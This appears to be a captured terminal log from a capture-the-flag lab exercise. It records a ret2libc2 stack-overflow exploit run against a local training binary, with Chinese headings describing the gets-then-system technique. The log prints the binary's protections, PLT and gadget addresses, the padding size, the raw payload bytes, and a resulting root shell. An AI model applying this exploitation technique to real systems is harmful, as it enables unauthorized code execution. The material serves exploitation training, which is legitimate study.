@@ -1,0 +1,32 @@
+Warning: _curses.error: setupterm: could not find terminfo database
+
+Terminal features will not be available.  Consider setting TERM variable to your current terminal name (or xterm).
+
+====================================================================
+[5/6] ret2libc2 —— 用 gets 把 /bin/sh 写进 .bss 再 system
+====================================================================
+[*] 目标二进制 : /lab/targets/ret2libc2
+[*] 保护情况   : RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x8048000)
+Stripped:   No
+[*] 二进制里有完整的 /bin/sh 字符串 : False
+[*] Loading gadgets for '/lab/targets/ret2libc2'
+[*] system@plt  = 0x08049060
+[*] gets@plt    = 0x08049040
+[*] buf2        = 0x0804c040  (.bss，可写可读)
+[*] 栈平衡 gadget = pop ebx; ret @ 0x0804901e
+[*] ebp - s     = 0x0000006c，填充 112 字节
+[*] payload 长度 = 136
+[x] Starting local process '/lab/targets/ret2libc2'
+[+] Starting local process '/lab/targets/ret2libc2': pid 157
+[*] menu initialized
+system() exists but /bin/sh is gone. Write it yourself.
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA@��@�`�ﾭ�@�
+=== PWNED ===
+uid=0(root) gid=0(root) groups=0(root)
+/lab/exp
+
+[*] Stopped process '/lab/targets/ret2libc2' (pid 157)
+[exit=0] exp_ret2libc2
